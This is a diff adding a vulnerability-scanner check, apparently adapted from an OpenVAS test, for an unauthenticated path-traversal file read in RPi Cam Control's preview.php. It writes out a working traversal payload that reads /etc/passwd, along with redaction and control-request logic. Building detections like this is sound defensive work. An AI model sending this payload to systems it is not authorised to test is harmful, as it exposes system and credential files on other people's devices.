@@ -1,0 +1,172 @@
+# RPi Cam Control < 6.4.34 — arbitrary file read through preview.php (download1)
+#
+# preview.php of the RPi Cam Control web interface (Raspberry Pi camera) builds the file name to
+# stream from the download1 POST field without confining it to the media folder, so a ../ path
+# followed by the ".v0000.t" suffix the application strips returns any file the web server user can
+# read. Fixed in 6.4.34.
+#
+# Detection (benign, read-only): POST <dir>/preview.php with
+#   download1=<16 x ../>etc/passwd.v0000.t
+# and match the CONTENT of /etc/passwd. QoD 75 (response analysis). The path travels in the request
+# body, so the HTTP client does not normalize it.
+#
+# Improvements over the source check (which looks for the passwd pattern in a 200 reply):
+#   - A control request (same field, an absent random directory that still ends with etc/passwd)
+#     must come back WITHOUT passwd content; a blanket responder or a honeypot keying a fake file on
+#     the file name is not reported (fail-closed: no control reply, no finding).
+#   - The account name (unless "root"), password field and gecos of the uid-0 line are redacted before
+#     they reach the finding.
+#   - The web root and the usual install folders (/html, /rpicam, /cam) are tried.
+#
+# No CVE is assigned to this behaviour.
+#
+# Source: OpenVAS/Greenbone NVT 2017/gb_rpi_cam_control_multiple_vuln.nasl (GPL-2.0-only).
+uid: 2ab63722-2dc3-4027-9ff0-bea40705c051
+name: "RPi Cam Control preview.php arbitrary file read"
+description: |
+  RPi Cam Control before 6.4.34, a web interface for the Raspberry Pi camera, reads the file named
+  by the download1 field of preview.php without confining it to the media folder, so an
+  unauthenticated attacker downloads any file the web server user can read.
+
+  The test POSTs preview.php with a ../ path to etc/passwd (plus the ".v0000.t" suffix the application
+  removes) in the web root and the /html, /rpicam and /cam folders, and reports the finding when the
+  reply holds passwd content. A control request for an absent random path through the same field
+  must not return passwd content, so a server that answers every request with the same content is not
+  reported. Only /etc/passwd is read, and the account name (unless root), password field and gecos of
+  the uid-0 line are redacted from the evidence.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [rpi-cam-control, raspberry-pi, camera, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://github.com/silvanmelchior/RPi_Cam_Web_Interface"
+  # OpenVAS/Greenbone NASL 2017/gb_rpi_cam_control_multiple_vuln.nasl (GPL-2.0-only)
+
+steps:
+  # ── Loop group: every following step runs once per install folder.
+  # Each pass resets the values it reads, so nothing is left over.
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/html", "/rpicam", "/cam"]
+
+  - id: init-passwd-m
+    action: set_var
+    var_name: passwd_m
+    var_value: {matched: false, captures: []}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-path
+    action: set_var
+    var_name: ctrl_path
+    var_value: ""
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # ── Linux: /etc/passwd ───────────────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: POST
+    path: "{{dir}}/preview.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "download1=../../../../../../../../../../../../../../../etc/passwd.v0000.t"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "true"
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  # name:pw:0:gid:gecos:home:shell — only the name, gid and home:shell are captured.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    condition: "true"
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    condition: "true"
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        if passwd_m.captures[0] == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  # ── Control: same parameter, absent random file — must NOT carry a file ──
+  # The absent path sits in a random missing directory but still ENDS with
+  # the file read (etc/passwd), so a honeypot
+  # that keys a fake file on that name or path suffix answers it too.
+  - id: control-path
+    action: script
+    code: |
+      let f = "etc/passwd";
+      "../../../../../../../../../../../../../../../noctis-absent-" + oob_token + "/" + f
+    condition: 'lin_proof != ""'
+    store_as: ctrl_path
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "{{dir}}/preview.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "download1={{ctrl_path}}.v0000.t"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\]|\\[boot loader\\])"
+    condition: 'lin_proof != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Findings (control answered and stayed clean) ─────────────────────────
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "RPi Cam Control preview.php arbitrary file read"
+        description: "An unauthenticated POST to preview.php with a ../ path in download1 to etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw reads any other file the web server user can read, such as the web server configuration."
+        remediation: "Upgrade RPi Cam Control to 6.4.34 or later, and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "POST {{dir}}/preview.php download1=../../../../../../../../../../../../../../../etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
